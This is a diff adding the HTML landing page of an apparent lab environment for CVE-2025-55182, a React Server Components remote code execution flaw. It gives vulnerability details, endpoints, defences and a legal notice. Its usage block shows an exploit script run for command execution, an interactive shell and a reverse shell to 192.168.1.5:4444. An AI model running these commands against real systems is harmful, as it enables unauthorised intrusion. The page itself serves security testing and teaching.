@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2025-55182 - React Server Components RCE Test Environment</title>
+    <script crossorigin src="https://unpkg.com/react@18/umd/react.production.min.js"></script>
+    <script crossorigin src="https://unpkg.com/react-dom@18/umd/react-dom.production.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+        .header {
+            background: rgba(255, 255, 255, 0.95);
+            color: #333;
+            padding: 40px;
+            border-radius: 20px;
+            margin-bottom: 30px;
+            text-align: center;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+        }
+        .header h1 {
+            font-size: 2.5em;
+            margin-bottom: 15px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        .header p {
+            font-size: 1.2em;
+            color: #666;
+        }
+        .warning-banner {
+            background: #fff3cd;
+            color: #856404;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 30px;
+            border-left: 5px solid #ffc107;
+            text-align: center;
+        }
+        .info-card {
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+            margin-bottom: 20px;
+        }
+        .info-card h2 {
+            color: #333;
+            margin-bottom: 20px;
+            border-bottom: 2px solid #667eea;
+            padding-bottom: 10px;
+        }
+        .endpoint-list {
+            list-style: none;
+            padding: 0;
+        }
+        .endpoint-item {
+            background: #f8f9fa;
+            border: 1px solid #dee2e6;
+            border-radius: 8px;
+            padding: 20px;
+            margin-bottom: 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .endpoint-method {
+            background: #28a745;
+            color: white;
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-weight: bold;
+            font-size: 0.9em;
+        }
+        .endpoint-path {
+            color: #333;
+            font-family: monospace;
+            font-size: 1.1em;
+        }
+        .code-block {
+            background: #2d2d2d;
+            color: #f8f8f2;
+            padding: 20px;
+            border-radius: 8px;
+            font-family: monospace;
+            font-size: 0.85em;
+            line-height: 1.6;
+            margin-top: 15px;
+            overflow-x: auto;
+        }
+        .footer {
+            text-align: center;
+            color: white;
+            padding: 20px;
+            font-size: 0.9em;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>CVE-2025-55182</h1>
+            <h2>React Server Components RCE 测试环境</h2>
+            <p>此环境包含React Server Components RCE漏洞，用于安全研究和教育目的。</p>
+        </div>
+
+        <div class="warning-banner">
+            <strong>⚠️ 安全警告：</strong>此环境存在已知的安全漏洞，应仅用于授权的安全测试和教育目的。
+        </div>
+
+        <div class="info-card">
+            <h2>📋 漏洞信息</h2>
+            <ul style="line-height: 2; color: #333;">
+                <li><strong>CVE编号：</strong>CVE-2025-55182</li>
+                <li><strong>漏洞类型：</strong>远程代码执行 (RCE)</li>
+                <li><strong>CVSS评分：</strong>9.8 (严重)</li>
+                <li><strong>影响组件：</strong>React Server Components (RSC)</li>
+                <li><strong>认证要求：</strong>无需认证</li>
+            </ul>
+        </div>
+
+        <div class="info-card">
+            <h2>🌐 可用端点</h2>
+            <ul class="endpoint-list">
+                <li class="endpoint-item">
+                    <span class="endpoint-method">GET</span>
+                    <span class="endpoint-path">/</span>
+                </li>
+                <li class="endpoint-item">
+                    <span class="endpoint-method">POST</span>
+                    <span class="endpoint-path">/_rsc</span>
+                </li>
+            </ul>
+        </div>
+
+        <div class="info-card">
+            <h2>🧪 测试方法</h2>
+            <ol style="line-height: 2; color: #333; margin-left: 20px;">
+                <li>使用提供的Python EXP工具</li>
+                <li>运行漏洞检测命令</li>
+                <li>执行命令验证RCE</li>
+                <li>尝试交互式Shell模式</li>
+            </ol>
+        </div>
+
+        <div class="info-card">
+            <h2>💻 EXP使用示例</h2>
+            <div class="code-block">
+# 1. 执行单个命令
+python exploit/cve_2025_55182.py -u http://localhost:3000 -c "whoami"
+
+# 2. 交互式Shell
+python exploit/cve_2025_55182.py -u http://localhost:3000 --shell
+
+# 3. 反向Shell
+python exploit/cve_2025_55182.py -u http://localhost:3000 --reverse 192.168.1.5:4444
+            </div>
+        </div>
+
+        <div class="info-card">
+            <h2>⚠️ 法律声明</h2>
+            <p style="color: #333; line-height: 1.8;">
+                此工具和环境仅用于授权的安全测试和教育目的。
+                在未经授权的情况下使用此工具攻击系统是非法的。
+                使用此工具即表示您同意遵守所有适用的法律和法规。
+            </p>
+        </div>
+
+        <div class="info-card">
+            <h2>🛡️ 防御建议</h2>
+            <ul style="line-height: 2; color: #333;">
+                <li>升级React到最新版本</li>
+                <li>禁用或限制RSC端点访问</li>
+                <li>实现输入验证和沙箱化</li>
+                <li>部署WAF规则监控可疑RSC请求</li>
+                <li>定期进行安全审计</li>
+            </ul>
+        </div>
+
+        <div class="footer">
+            <p>⚠️ 此环境包含已知漏洞，切勿在生产环境中部署！</p>
+            <p>📚 完整文档请参考项目README.md文件</p>
+        </div>
+    </div>
+
+    <script>
+        // 简化的RSC端点处理（用于演示）
+        // 实际EXP会直接发送恶意RSC payload
+        window.addEventListener('DOMContentLoaded', function() {
+            console.log('CVE-2025-55182 测试环境已加载');
+            console.log('React版本:', React.version);
+            console.log('目标端点:', '/_rsc');
+        });
+    </script>
+</body>
+</html>
